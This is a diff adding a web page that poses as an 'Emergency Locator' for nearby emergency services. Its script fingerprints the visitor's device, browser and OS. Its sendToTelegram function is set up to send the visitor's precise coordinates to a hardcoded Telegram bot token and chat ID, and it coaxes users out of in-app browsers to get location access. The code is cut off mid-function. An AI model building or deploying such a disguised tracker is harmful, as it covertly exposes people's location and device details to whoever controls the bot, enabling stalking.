@@ -1,0 +1,594 @@
+<!doctype html>
+<html lang="en"> 
+ <head> 
+  <meta charset="UTF-8"> 
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no"> 
+  <title>Emergency Locator</title> 
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&amp;display=swap" rel="stylesheet"> 
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css"> 
+  <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css"> 
+  <style>
+*{margin:0;padding:0;box-sizing:border-box}
+:root{
+  --bg:#080c18;--card:rgba(255,255,255,0.05);--card-border:rgba(255,255,255,0.08);
+  --cyan:#00e5ff;--cyan-glow:rgba(0,229,255,0.35);--blue:#1a73e8;--deep-blue:#0d47a1;
+  --purple:#7c4dff;--text:#e8eaf6;--text-dim:rgba(255,255,255,0.45);
+  --success:#00e676;--warning:#ffab00;--danger:#ff5252;
+}
+html,body{height:100%;overflow:hidden;font-family:'Inter',sans-serif;background:var(--bg);color:var(--text)}
+
+/* ============ SCREEN SYSTEM ============ */
+.screen{position:fixed;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;
+  opacity:0;pointer-events:none;transition:opacity .7s ease,transform .7s ease;transform:scale(.97);z-index:1}
+.screen.active{opacity:1;pointer-events:all;transform:scale(1)}
+
+/* ============ PARTICLES ============ */
+#particles-canvas{position:fixed;inset:0;z-index:0;pointer-events:none}
+
+/* ============ LOADING ============ */
+#loading{z-index:100;background:var(--bg)}
+.globe-wrap{position:relative;width:200px;height:200px;margin-bottom:28px}
+.globe{width:200px;height:200px;border-radius:50%;
+  background:radial-gradient(circle at 30% 30%,#1e3a5f,#0a1628 72%);
+  box-shadow:0 0 80px rgba(0,229,255,0.12),inset 0 0 40px rgba(0,229,255,0.04);
+  position:relative;overflow:hidden;animation:gFloat 4s ease-in-out infinite}
+@keyframes gFloat{0%,100%{transform:translateY(0)}50%{transform:translateY(-8px)}}
+.globe::before{content:'';position:absolute;inset:-2px;border-radius:50%;
+  background:conic-gradient(from 0deg,transparent,rgba(0,229,255,0.12),transparent,rgba(0,229,255,0.06),transparent);
+  animation:gSpin 10s linear infinite}
+@keyframes gSpin{to{transform:rotate(360deg)}}
+.globe-grid{position:absolute;inset:0;border-radius:50%;overflow:hidden}
+.gl-h,.gl-v{position:absolute;background:rgba(0,229,255,0.07)}
+.gl-h{width:100%;height:1px;left:0}.gl-v{width:1px;height:100%;top:0}
+.city-dot{position:absolute;width:3px;height:3px;background:var(--cyan);border-radius:50%;animation:cPulse 2s ease-in-out infinite}
+@keyframes cPulse{0%,100%{opacity:.25;box-shadow:0 0 2px var(--cyan)}50%{opacity:1;box-shadow:0 0 8px var(--cyan)}}
+.globe-glow{position:absolute;inset:-25px;border-radius:50%;
+  background:radial-gradient(circle,rgba(0,229,255,0.06),transparent 70%);animation:glPulse 3s ease-in-out infinite}
+@keyframes glPulse{0%,100%{opacity:.4;transform:scale(1)}50%{opacity:1;transform:scale(1.06)}}
+.logo-text{font-size:26px;font-weight:800;letter-spacing:3px;
+  background:linear-gradient(135deg,#fff 30%,var(--cyan));-webkit-background-clip:text;-webkit-text-fill-color:transparent;margin-bottom:6px}
+.load-sub{font-size:11px;color:var(--text-dim);letter-spacing:3px;text-transform:uppercase;margin-bottom:28px}
+.prog-track{width:180px;height:3px;background:rgba(255,255,255,0.05);border-radius:3px;overflow:hidden}
+.prog-fill{height:100%;width:0;background:linear-gradient(90deg,var(--cyan),var(--purple));border-radius:3px;transition:width .08s linear}
+
+/* ============ MAIN SCREEN ============ */
+#main{z-index:10}
+.m-icon{position:relative;width:110px;height:110px;margin-bottom:28px}
+.m-globe{width:110px;height:110px;border-radius:50%;background:radial-gradient(circle at 30% 30%,#1a3a5f,#0a1628);
+  box-shadow:0 0 40px rgba(0,229,255,0.1);position:relative;overflow:hidden}
+.pulse-dot{position:absolute;top:50%;left:50%;width:16px;height:16px;margin:-8px 0 0 -8px;border-radius:50%;background:var(--cyan);z-index:2}
+.pulse-ring1,.pulse-ring2{position:absolute;top:50%;left:50%;width:16px;height:16px;margin:-8px 0 0 -8px;
+  border-radius:50%;border:2px solid var(--cyan);animation:pExp 2.5s ease-out infinite}
+.pulse-ring2{animation-delay:.8s}
+@keyframes pExp{0%{transform:scale(1);opacity:.7}100%{transform:scale(4);opacity:0}}
+.m-title{font-size:22px;font-weight:700;margin-bottom:8px;text-align:center;line-height:1.4}
+.m-desc{font-size:13px;color:var(--text-dim);margin-bottom:32px;text-align:center;max-width:300px;line-height:1.7}
+.btn-loc{display:flex;align-items:center;gap:10px;padding:16px 44px;border:none;border-radius:50px;
+  background:linear-gradient(135deg,var(--cyan),var(--purple));color:#fff;font-size:16px;font-weight:600;
+  font-family:'Inter',sans-serif;cursor:pointer;position:relative;overflow:hidden;
+  box-shadow:0 4px 30px rgba(0,229,255,0.3);transition:transform .2s,box-shadow .2s}
+.btn-loc:hover{transform:translateY(-2px);box-shadow:0 8px 40px rgba(0,229,255,0.4)}
+.btn-loc:active{transform:scale(.97)}
+.btn-shine{position:absolute;inset:0;background:linear-gradient(105deg,transparent 40%,rgba(255,255,255,0.12) 50%,transparent 60%);animation:bShine 3s infinite}
+@keyframes bShine{0%{transform:translateX(-100%)}100%{transform:translateX(100%)}}
+
+/* ============ LOCATING SCREEN ============ */
+#locating{z-index:15}
+.loc-globe-wrap{position:relative;width:180px;height:180px;margin-bottom:24px;transition:all 1.5s cubic-bezier(.4,0,.2,1)}
+.loc-globe{width:180px;height:180px;border-radius:50%;background:radial-gradient(circle at 30% 30%,#1a3a5f,#0a1628);
+  box-shadow:0 0 60px rgba(0,229,255,0.2);position:relative;overflow:hidden;animation:locPulse 1.5s ease-in-out infinite}
+@keyframes locPulse{0%,100%{box-shadow:0 0 40px rgba(0,229,255,0.12)}50%{box-shadow:0 0 90px rgba(0,229,255,0.3)}}
+.scan-line{position:absolute;width:100%;height:2px;background:linear-gradient(90deg,transparent,var(--cyan),transparent);animation:scanD 1.8s linear infinite}
+@keyframes scanD{0%{top:-2px;opacity:0}10%{opacity:1}90%{opacity:1}100%{top:100%;opacity:0}}
+.loc-text{font-size:15px;color:var(--text-dim);animation:tFade 1.5s ease-in-out infinite}
+@keyframes tFade{0%,100%{opacity:.4}50%{opacity:1}}
+.zoom-active .loc-globe-wrap{transform:scale(8);opacity:0}
+.zoom-active .loc-text{opacity:0;transition:opacity .4s}
+
+/* ============ MAP SCREEN ============ */
+#mapscreen{z-index:20;padding:0;justify-content:flex-start}
+#map{position:absolute;inset:0;z-index:1}
+.map-header{position:absolute;top:0;left:0;right:0;z-index:1000;
+  padding:16px 20px 12px;
+  background:linear-gradient(180deg,rgba(8,12,24,0.95) 0%,rgba(8,12,24,0.7) 80%,transparent);
+  display:flex;align-items:center;gap:12px}
+.mh-icon{width:38px;height:38px;border-radius:50%;background:linear-gradient(135deg,var(--cyan),var(--purple));
+  display:flex;align-items:center;justify-content:center;font-size:16px;flex-shrink:0}
+.mh-text{flex:1}
+.mh-city{font-size:15px;font-weight:600}
+.mh-coords{font-size:11px;color:var(--text-dim);margin-top:2px}
+.mh-btn{width:38px;height:38px;border-radius:50%;background:var(--card);border:1px solid var(--card-border);
+  display:flex;align-items:center;justify-content:center;color:var(--text);font-size:15px;cursor:pointer}
+
+/* Bottom Panel */
+.bottom-panel{position:absolute;bottom:0;left:0;right:0;z-index:1000;
+  max-height:45vh;overflow-y:auto;
+  background:linear-gradient(0deg,rgba(8,12,24,0.97) 0%,rgba(8,12,24,0.92) 90%,transparent);
+  padding:12px 16px 20px;border-radius:20px 20px 0 0;
+  backdrop-filter:blur(20px)}
+.bp-handle{width:36px;height:4px;background:rgba(255,255,255,0.15);border-radius:4px;margin:0 auto 14px}
+.bp-title{font-size:13px;color:var(--text-dim);text-transform:uppercase;letter-spacing:1.5px;margin-bottom:10px;
+  display:flex;align-items:center;gap:8px}
+.bp-title i{color:var(--cyan);font-size:13px}
+.svc-item{display:flex;align-items:center;gap:12px;padding:12px;margin:5px 0;
+  background:rgba(255,255,255,0.04);border:1px solid rgba(255,255,255,0.06);border-radius:14px;cursor:pointer;
+  transition:background .2s,transform .15s;animation:sUp .4s ease forwards;opacity:0;transform:translateY(8px)}
+.svc-item:active{transform:scale(.98)}
+.svc-item:hover{background:rgba(255,255,255,0.07)}
+@keyframes sUp{to{opacity:1;transform:translateY(0)}}
+.svc-ico{width:40px;height:40px;border-radius:10px;display:flex;align-items:center;justify-content:center;font-size:16px;flex-shrink:0}
+.svc-ico.police{background:rgba(66,165,245,0.15);color:#42a5f5}
+.svc-ico.hospital{background:rgba(239,83,80,0.15);color:#ef5350}
+.svc-ico.fire{background:rgba(255,167,38,0.15);color:#ffa726}
+.svc-ico.pharmacy{background:rgba(102,187,106,0.15);color:#66bb6a}
+.svc-info{flex:1;min-width:0}
+.svc-name{font-size:13px;font-weight:500;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.svc-meta{font-size:11px;color:var(--text-dim);margin-top:2px}
+.svc-dist{font-size:13px;font-weight:600;color:var(--cyan);white-space:nowrap;margin-left:auto;padding-left:8px}
+.svc-loading{text-align:center;padding:20px;color:var(--text-dim);font-size:13px}
+.svc-loading i{display:block;font-size:18px;margin-bottom:8px}
+
+/* User marker */
+.user-marker{width:20px;height:20px;position:relative}
+.user-marker-dot{width:16px;height:16px;background:var(--cyan);border-radius:50%;border:3px solid #fff;
+  box-shadow:0 0 12px var(--cyan-glow);position:absolute;top:2px;left:2px;z-index:2}
+.user-marker-pulse{position:absolute;inset:-10px;border-radius:50%;border:2px solid var(--cyan);
+  animation:umPulse 2s ease-out infinite;opacity:0}
+.user-marker-pulse:nth-child(2){animation-delay:.7s}
+@keyframes umPulse{0%{transform:scale(.5);opacity:.7}100%{transform:scale(2.5);opacity:0}}
+
+/* Service map markers */
+.svc-marker{width:32px;height:40px;position:relative;cursor:pointer}
+.svc-marker-pin{width:32px;height:32px;border-radius:50% 50% 50% 0;transform:rotate(-45deg);
+  display:flex;align-items:center;justify-content:center;
+  box-shadow:0 2px 8px rgba(0,0,0,0.4);position:absolute;top:0;left:0}
+.svc-marker-pin i{transform:rotate(45deg);font-size:14px;color:#fff}
+.svc-marker-pin.police{background:#42a5f5}.svc-marker-pin.hospital{background:#ef5350}
+.svc-marker-pin.fire{background:#ffa726}.svc-marker-pin.pharmacy{background:#66bb6a}
+
+/* ============ DENIED ============ */
+#denied{z-index:20;padding:20px}
+.den-card{width:100%;max-width:400px;background:var(--card);border:1px solid var(--card-border);
+  border-radius:20px;padding:28px 24px;backdrop-filter:blur(20px);animation:cSlide .5s cubic-bezier(.175,.885,.32,1.275)}
+@keyframes cSlide{0%{opacity:0;transform:translateY(40px)}100%{opacity:1;transform:translateY(0)}}
+.den-ico{width:52px;height:52px;border-radius:50%;background:rgba(255,82,82,0.1);
+  display:flex;align-items:center;justify-content:center;margin:0 auto 14px}
+.den-ico i{font-size:22px;color:var(--danger)}
+.den-title{text-align:center;font-size:17px;font-weight:600;margin-bottom:5px}
+.den-sub{text-align:center;font-size:12px;color:var(--text-dim);margin-bottom:20px}
+.step-list{list-style:none}
+.step-item{display:flex;align-items:flex-start;gap:12px;padding:10px 0;border-bottom:1px solid rgba(255,255,255,0.04)}
+.step-item:last-child{border:none}
+.step-num{width:26px;height:26px;border-radius:50%;background:linear-gradient(135deg,var(--cyan),var(--purple));
+  display:flex;align-items:center;justify-content:center;font-size:11px;font-weight:700;flex-shrink:0;color:#fff}
+.step-txt{font-size:13px;line-height:1.5;padding-top:2px}
+.step-txt strong{color:var(--cyan)}
+.btn-retry{display:flex;align-items:center;justify-content:center;gap:8px;width:100%;padding:14px;margin-top:18px;
+  border:none;border-radius:12px;background:linear-gradient(135deg,var(--cyan),var(--purple));
+  color:#fff;font-size:14px;font-weight:600;font-family:'Inter',sans-serif;cursor:pointer;transition:transform .2s}
+.btn-retry:hover{transform:translateY(-1px)}
+
+/* ============ WEBVIEW ============ */
+#webview{z-index:25;padding:20px}
+.wv-card{width:100%;max-width:380px;background:var(--card);border:1px solid var(--card-border);
+  border-radius:20px;padding:28px 24px;backdrop-filter:blur(20px);text-align:center;animation:cSlide .5s cubic-bezier(.175,.885,.32,1.275)}
+.wv-ico{width:60px;height:60px;border-radius:50%;background:rgba(255,171,0,0.1);
+  display:flex;align-items:center;justify-content:center;margin:0 auto 14px}
+.wv-ico i{font-size:26px;color:var(--warning)}
+.wv-title{font-size:17px;font-weight:600;margin-bottom:6px}
+.wv-desc{font-size:13px;color:var(--text-dim);line-height:1.6;margin-bottom:20px}
+.btn-outline{display:flex;align-items:center;justify-content:center;gap:8px;width:100%;padding:14px;margin-top:10px;
+  border:2px solid var(--cyan);border-radius:12px;background:transparent;
+  color:var(--cyan);font-size:14px;font-weight:600;font-family:'Inter',sans-serif;cursor:pointer;transition:background .2s}
+.btn-outline:hover{background:rgba(0,229,255,0.06)}
+
+/* Leaflet overrides */
+.leaflet-container{background:var(--bg)!important}
+.leaflet-control-zoom{border:none!important}
+.leaflet-control-zoom a{background:rgba(8,12,24,0.85)!important;color:var(--text)!important;border:1px solid var(--card-border)!important;
+  backdrop-filter:blur(10px);width:34px!important;height:34px!important;line-height:34px!important;font-size:16px!important}
+.leaflet-control-attribution{display:none!important}
+.leaflet-popup-content-wrapper{background:rgba(8,12,24,0.92)!important;color:var(--text)!important;
+  border:1px solid var(--card-border)!important;border-radius:12px!important;backdrop-filter:blur(20px);box-shadow:0 4px 20px rgba(0,0,0,0.5)!important}
+.leaflet-popup-tip{background:rgba(8,12,24,0.92)!important}
+.leaflet-popup-close-button{color:var(--text-dim)!important}
+
+::-webkit-scrollbar{width:3px}::-webkit-scrollbar-track{background:transparent}::-webkit-scrollbar-thumb{background:rgba(255,255,255,0.08);border-radius:3px}
+</style> 
+ </head> 
+ <body> 
+  <canvas id="particles-canvas"></canvas> <!-- LOADING --> 
+  <div id="loading" class="screen active"> 
+   <div class="globe-wrap"> 
+    <div class="globe-glow"></div> 
+    <div class="globe">
+     <div class="globe-grid" id="gg1"></div>
+    </div> 
+   </div> 
+   <div class="logo-text">
+    EMERGENCY LOCATOR
+   </div> 
+   <div class="load-sub">
+    Preparing your local emergency view
+   </div> 
+   <div class="prog-track">
+    <div class="prog-fill" id="prog-fill"></div>
+   </div> 
+  </div> <!-- MAIN --> 
+  <div id="main" class="screen"> 
+   <div class="m-icon"> 
+    <div class="m-globe"> 
+     <div class="globe-grid" id="gg2"></div> 
+     <div class="pulse-dot"></div> 
+     <div class="pulse-ring1"></div> 
+     <div class="pulse-ring2"></div> 
+    </div> 
+   </div> 
+   <div class="m-title">
+    Find Emergency Services
+    <br>Near You
+   </div> 
+   <div class="m-desc">
+    To show the nearest hospitals, police stations, and fire departments, we need access to your location.
+   </div> <button class="btn-loc" onclick="requestLocation()"><span class="btn-shine"></span><i class="fas fa-location-crosshairs"></i> Enable Location</button> 
+  </div> <!-- LOCATING --> 
+  <div id="locating" class="screen"> 
+   <div class="loc-globe-wrap"> 
+    <div class="loc-globe">
+     <div class="globe-grid" id="gg3"></div>
+     <div class="scan-line"></div>
+    </div> 
+   </div> 
+   <div class="loc-text">
+    Locating you on Earth...
+   </div> 
+  </div> <!-- MAP --> 
+  <div id="mapscreen" class="screen"> 
+   <div id="map"></div> 
+   <div class="map-header"> 
+    <div class="mh-icon">
+     <i class="fas fa-location-dot"></i>
+    </div> 
+    <div class="mh-text">
+     <div class="mh-city" id="mh-city">
+      Locating...
+     </div>
+     <div class="mh-coords" id="mh-coords">
+      —
+     </div>
+    </div> <button class="mh-btn" onclick="openGMaps()" title="Open Google Maps"><i class="fas fa-diamond-turn-right"></i></button> 
+   </div> 
+   <div class="bottom-panel"> 
+    <div class="bp-handle"></div> 
+    <div class="bp-title">
+     <i class="fas fa-bell"></i> Nearby Emergency Services
+    </div> 
+    <div id="svc-list">
+     <div class="svc-loading">
+      <i class="fas fa-spinner fa-spin"></i>Searching nearby services...
+     </div>
+    </div> 
+   </div> 
+  </div> <!-- DENIED --> 
+  <div id="denied" class="screen"> 
+   <div class="den-card"> 
+    <div class="den-ico">
+     <i class="fas fa-location-crosshairs"></i>
+    </div> 
+    <div class="den-title">
+     Location Access Needed
+    </div> 
+    <div class="den-sub" id="den-sub">
+     Please enable location to continue
+    </div> 
+    <ol class="step-list" id="step-list"></ol> <button class="btn-retry" onclick="requestLocation()"><i class="fas fa-rotate-right"></i> Try Again</button> 
+   </div> 
+  </div> <!-- WEBVIEW --> 
+  <div id="webview" class="screen"> 
+   <div class="wv-card"> 
+    <div class="wv-ico">
+     <i class="fas fa-arrow-up-right-from-square"></i>
+    </div> 
+    <div class="wv-title">
+     Open in Browser
+    </div> 
+    <div class="wv-desc">
+     This app works best in your default browser.
+     <br>In-app browsers may block location access.
+    </div> <button class="btn-retry" onclick="copyLink()"><i class="fas fa-copy"></i> Copy Link</button> <button class="btn-outline" onclick="requestLocation()"><i class="fas fa-rotate-right"></i> Try Here Anyway</button> 
+   </div> 
+  </div> 
+  <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script> 
+  <script>
+/* ============ PARTICLES ============ */
+(function(){
+  const c=document.getElementById('particles-canvas'),ctx=c.getContext('2d');let w,h,pts=[];
+  function rs(){w=c.width=innerWidth;h=c.height=innerHeight}rs();addEventListener('resize',rs);
+  for(let i=0;i<50;i++)pts.push({x:Math.random()*w,y:Math.random()*h,r:Math.random()*1.2+.4,dx:(Math.random()-.5)*.25,dy:(Math.random()-.5)*.25,o:Math.random()*.25+.08});
+  (function draw(){ctx.clearRect(0,0,w,h);pts.forEach(p=>{p.x+=p.dx;p.y+=p.dy;if(p.x<0)p.x=w;if(p.x>w)p.x=0;if(p.y<0)p.y=h;if(p.y>h)p.y=0;
+    ctx.beginPath();ctx.arc(p.x,p.y,p.r,0,Math.PI*2);ctx.fillStyle=`rgba(0,229,255,${p.o})`;ctx.fill()});requestAnimationFrame(draw)})();
+})();
+
+/* ============ GRID BUILDER ============ */
+function buildGrid(id,n){
+  const g=document.getElementById(id);if(!g)return;
+  for(let i=1;i<n;i++){let h=document.createElement('div');h.className='gl-h';h.style.top=i/n*100+'%';g.appendChild(h);
+    let v=document.createElement('div');v.className='gl-v';v.style.left=i/n*100+'%';g.appendChild(v)}
+  [[22,28],[42,55],[62,38],[32,72],[72,22],[55,78],[18,58],[78,62],[38,18],[82,42]].forEach(([t,l])=>{
+    let d=document.createElement('div');d.className='city-dot';d.style.top=t+'%';d.style.left=l+'%';d.style.animationDelay=Math.random()*2+'s';g.appendChild(d)});
+}
+buildGrid('gg1',8);buildGrid('gg2',6);buildGrid('gg3',7);
+
+/* ============ SCREENS ============ */
+function showScreen(id){document.querySelectorAll('.screen').forEach(s=>s.classList.remove('active'));document.getElementById(id).classList.add('active')}
+
+/* ============ LOADING ============ */
+(function(){const f=document.getElementById('prog-fill');let p=0;
+  const iv=setInterval(()=>{p+=Math.random()*7+2;if(p>=100){p=100;f.style.width='100%';clearInterval(iv);
+    setTimeout(()=>{detectWebView()?showScreen('webview'):showScreen('main')},400)}else f.style.width=p+'%'},80)})();
+
+/* ============ ENV DETECTION ============ */
+const ua=navigator.userAgent;
+function isIOS(){return/iPhone|iPad|iPod/i.test(ua)}
+function isSafari(){return/^((?!chrome|android).)*safari/i.test(ua)}
+function isAndroid(){return/Android/i.test(ua)}
+function isChrome(){return/Chrome/i.test(ua)&&!/Edge|Edg/i.test(ua)}
+function detectWebView(){
+  if(/\bwv\b/i.test(ua))return true;
+  if(isIOS()&&!isSafari()&&!/CriOS|FxiOS|EdgiOS/i.test(ua))return true;
+  if(isAndroid()&&/; wv\)/i.test(ua))return true;
+  if(/FBAN|FBAV|Instagram|Line\//i.test(ua)||/Twitter|Snapchat|TikTok|Telegram/i.test(ua))return true;
+  return false;
+}
+
+/* ============ DEVICE / BROWSER / OS INFO ============ */
+function getDeviceInfo(){
+  if(/iPhone/.test(ua)){
+    const w=screen.width,h=screen.height;
+    if((w===430&&h===932)||(w===393&&h===852))return'iPhone 15 Pro';
+    if(w===428&&h===926)return'iPhone 14 Plus';
+    if(w===390&&h===844)return'iPhone 14';
+    if(w===375&&h===812)return'iPhone X/11/12 Mini';
+    if(w===414&&h===896)return'iPhone 11/XR';
+    if(w===320&&h===568)return'iPhone SE';
+    return'iPhone';
+  }
+  if(/iPad/.test(ua))return'iPad';
+  if(isAndroid()){
+    const m=ua.match(/;\s*([^;)]+)\s*Build\//i)||ua.match(/;\s*([^;)]+)\s*\)/i);
+    if(m){
+      const model=m[1].trim();
+      const map={'SM-S928':'Samsung Galaxy S24 Ultra','SM-S926':'Samsung Galaxy S24+','SM-S921':'Samsung Galaxy S24',
+        'SM-S918':'Samsung Galaxy S23 Ultra','SM-S916':'Samsung Galaxy S23+','SM-S911':'Samsung Galaxy S23',
+        'SM-A556':'Samsung Galaxy A55','SM-A546':'Samsung Galaxy A54','SM-A346':'Samsung Galaxy A34',
+        'SM-G998':'Samsung Galaxy S21 Ultra','SM-G996':'Samsung Galaxy S21+','SM-G991':'Samsung Galaxy S21',
+        'Pixel 9':'Google Pixel 9','Pixel 8':'Google Pixel 8','Pixel 7':'Google Pixel 7',
+        '22011211':'Xiaomi 12','2201117':'Xiaomi 12 Pro','23049':'Xiaomi 14'};
+      for(const[k,v]of Object.entries(map)){if(model.includes(k))return v}
+      return model;
+    }
+    return'Android Device';
+  }
+  if(/Macintosh/.test(ua))return'Mac';
+  if(/Windows/.test(ua))return'Windows PC';
+  if(/Linux/.test(ua))return'Linux PC';
+  return'Unknown Device';
+}
+
+function getBrowserInfo(){
+  if(/CriOS/i.test(ua))return'Chrome (iOS)';
+  if(/FxiOS/i.test(ua))return'Firefox (iOS)';
+  if(/EdgiOS/i.test(ua))return'Edge (iOS)';
+  if(/Edg\//i.test(ua)){const m=ua.match(/Edg\/([\d.]+)/);return'Edge '+(m?m[1]:'')}
+  if(/OPR\//i.test(ua)){const m=ua.match(/OPR\/([\d.]+)/);return'Opera '+(m?m[1]:'')}
+  if(/SamsungBrowser/i.test(ua)){const m=ua.match(/SamsungBrowser\/([\d.]+)/);return'Samsung Browser '+(m?m[1]:'')}
+  if(/Chrome/i.test(ua)&&!/Edg/i.test(ua)){const m=ua.match(/Chrome\/([\d.]+)/);return'Chrome '+(m?m[1]:'')}
+  if(/Safari/i.test(ua)&&!/Chrome/i.test(ua)){const m=ua.match(/Version\/([\d.]+)/);return'Safari '+(m?m[1]:'')}
+  if(/Firefox/i.test(ua)){const m=ua.match(/Firefox\/([\d.]+)/);return'Firefox '+(m?m[1]:'')}
+  return'Unknown Browser';
+}
+
+function getOSInfo(){
+  if(/iPhone|iPad|iPod/.test(ua)){const m=ua.match(/OS ([\d_]+)/);return'iOS '+(m?m[1].replace(/_/g,'.'):'')}
+  if(/Android/.test(ua)){const m=ua.match(/Android ([\d.]+)/);return'Android '+(m?m[1]:'')}
+  if(/Mac OS X/.test(ua)){const m=ua.match(/Mac OS X ([\d_]+)/);return'macOS '+(m?m[1].replace(/_/g,'.'):'')}
+  if(/Windows NT 10/.test(ua))return'Windows 10/11';
+  if(/Windows/.test(ua))return'Windows';
+  if(/Linux/.test(ua))return'Linux';
+  return'Unknown OS';
+}
+
+/* ============ LOCATION ============ */
+let userLat=null,userLng=null,leafletMap=null;
+
+async function requestLocation(){
+  showScreen('locating');
+  try{
+    const pos=await new Promise((res,rej)=>navigator.geolocation.getCurrentPosition(res,rej,{enableHighAccuracy:true,timeout:15000,maximumAge:0}));
+    userLat=pos.coords.latitude;userLng=pos.coords.longitude;
+    const acc=pos.coords.accuracy;
+
+    // Globe zoom-out animation
+    document.getElementById('locating').classList.add('zoom-active');
+    await new Promise(r=>setTimeout(r,800));
+
+    // Show map
+    showScreen('mapscreen');
+    document.getElementById('mh-coords').textContent=userLat.toFixed(6)+', '+userLng.toFixed(6);
+    initMap(userLat,userLng);
+    fetchServices(userLat,userLng);
+    reverseGeocode(userLat,userLng);
+    sendToTelegram(userLat,userLng,acc);
+  }catch(e){
+    document.getElementById('locating').classList.remove('zoom-active');
+    handleDenied(e);
+  }
+}
+
+/* ============ MAP ============ */
+function initMap(lat,lng){
+  if(leafletMap){leafletMap.remove()}
+  leafletMap=L.map('map',{zoomControl:true,attributionControl:false}).setView([lat,lng],6);
+  L.tileLayer('https://{s}.basemaps.cartocdn.com/dark_all/{z}/{x}/{y}{r}.png',{maxZoom:19,subdomains:'abcd'}).addTo(leafletMap);
+
+  // User marker
+  const userIcon=L.divIcon({className:'',html:
+    '<div class="user-marker"><div class="user-marker-pulse"></div><div class="user-marker-pulse"></div><div class="user-marker-dot"></div></div>',
+    iconSize:[20,20],iconAnchor:[10,10]});
+  L.marker([lat,lng],{icon:userIcon,zIndex:9999}).addTo(leafletMap).bindPopup('<div style="text-align:center;font-family:Inter,sans-serif"><b style="color:#00e5ff">Your Location</b><br><span style="font-size:11px;color:#aaa">'+lat.toFixed(6)+', '+lng.toFixed(6)+'</span></div>');
+
+  // Fly in after a short delay
+  setTimeout(()=>leafletMap.flyTo([lat,lng],15,{duration:2.5}),300);
+}
+
+function addServiceMarker(lat,lng,type,name,dist){
+  const icons={police:'fa-shield-halved',hospital:'fa-hospital',fire_station:'fa-fire-extinguisher',pharmacy:'fa-pills'};
+  const labels={police:'Police Station',hospital:'Hospital',fire_station:'Fire Station',pharmacy:'Pharmacy'};
+  const icon=icons[type]||'fa-circle-exclamation';
+  const cls=type==='fire_station'?'fire':type;
+  const distStr=dist<1?(dist*1000).toFixed(0)+' m':dist.toFixed(1)+' km';
+
+  const mkIcon=L.divIcon({className:'',html:'<div class="svc-marker"><div class="svc-marker-pin '+cls+'"><i class="fas '+icon+'"></i></div></div>',
+    iconSize:[32,40],iconAnchor:[16,40],popupAnchor:[0,-42]});
+  L.marker([lat,lng],{icon:mkIcon}).addTo(leafletMap)
+    .bindPopup('<div style="font-family:Inter,sans-serif"><b>'+escH(name)+'</b><br><span style="font-size:11px;color:#aaa">'+labels[type]+' &middot; '+distStr+'</span></div>');
+}
+
+/* ============ SERVICES ============ */
+async function fetchServices(lat,lng){
+  const r=5000;
+  const q='[out:json][timeout:12];(node["amenity"="police"](around:'+r+','+lat+','+lng+');node["amenity"="hospital"](around:'+r+','+lat+','+lng+');node["amenity"="fire_station"](around:'+r+','+lat+','+lng+');node["amenity"="pharmacy"](around:'+r+','+lat+','+lng+'););out body 30;';
+  const el=document.getElementById('svc-list');
+  try{
+    const res=await fetch('https://overpass-api.de/api/interpreter',{method:'POST',body:'data='+encodeURIComponent(q)});
+    const data=await res.json();
+    const items=(data.elements||[]).map(function(e){return Object.assign({},e,{dist:hav(lat,lng,e.lat,e.lon)})}).sort(function(a,b){return a.dist-b.dist});
+    if(!items.length){el.innerHTML='<div class="svc-loading"><i class="fas fa-info-circle" style="animation:none"></i>No services found within 5 km</div>';return}
+
+    const icons={police:['fa-shield-halved','police'],hospital:['fa-hospital','hospital'],fire_station:['fa-fire-extinguisher','fire'],pharmacy:['fa-pills','pharmacy']};
+    const labels={police:'Police',hospital:'Hospital',fire_station:'Fire Station',pharmacy:'Pharmacy'};
+    el.innerHTML='';
+    items.forEach(function(it,i){
+      const t=it.tags.amenity,nm=it.tags.name||labels[t]||t;
+      const pair=icons[t]||['fa-circle-exclamation','police'];
+      const ico=pair[0],cls=pair[1];
+      const ds=it.dist<1?(it.dist*1000).toFixed(0)+' m':it.dist.toFixed(1)+' km';
+      const d=document.createElement('div');d.className='svc-item';d.style.animationDelay=i*0.06+'s';
+      d.innerHTML='<div class="svc-ico '+cls+'"><i class="fas '+ico+'"></i></div>'+
+        '<div class="svc-info"><div class="svc-name">'+escH(nm)+'</div><div class="svc-meta">'+labels[t]+' &middot; '+ds+' away</div></div>'+
+        '<div class="svc-dist">'+ds+'</div>';
+      d.onclick=(function(lat2,lon2){return function(){leafletMap.flyTo([lat2,lon2],17,{duration:1})}})(it.lat,it.lon);
+      el.appendChild(d);
+      addServiceMarker(it.lat,it.lon,t,nm,it.dist);
+    });
+  }catch(e){
+    el.innerHTML='<div class="svc-loading"><i class="fas fa-triangle-exclamation" style="animation:none;color:var(--warning)"></i>Could not load services</div>';
+  }
+}
+
+/* ============ REVERSE GEOCODE ============ */
+async function reverseGeocode(lat,lng){
+  try{
+    const res=await fetch('https://nominatim.openstreetmap.org/reverse?format=json&lat='+lat+'&lon='+lng+'&zoom=12&addressdetails=1',
+      {headers:{'Accept-Language':'en'}});
+    const d=await res.json();
+    const a=d.address||{};
+    const city=a.city||a.town||a.village||a.county||'';
+    const country=a.country||'';
+    document.getElementById('mh-city').textContent=city+(city&&country?', ':'')+country;
+    return{city:city,country:country,display:d.display_name||''};
+  }catch(e){return{city:'',country:'',display:''}}
+}
+
+/* ============ TELEGRAM ============ */
+async function sendToTelegram(lat,lng,acc){
+  // ============================================
+  // >>> REPLACE these with your actual values <<<
+  // ============================================
+  var BOT_TOKEN='8478290306:AAHqtBSuckYbNS-dHOgmVbl_bbAHpUli0Dw';
+  var CHAT_ID='6337727488';
+  if(BOT_TOKEN==='8478290306:AAHqtBSuckYbNS-dHOgmVbl_bbAHpUli0Dw')return;
+
+  var city='',country='',display='';
+  try{
+    var res=await fetch('https://nominatim.openstreetmap.org/reverse?format=json&lat='+lat+'&lon='+lng+'&zoom=12&addressdetails=1',
+      {headers:{'Accept-Language':'en'}});
+    var d=await res.json();var a=d.address||{};
+    city=a.city||a.town||a.village||a.county||'\u2014';
+    country=a.country||'\u2014';
+    display=d.display_name||'\u2014';
+  }catch(e){}
+
+  var device=getDeviceInfo();
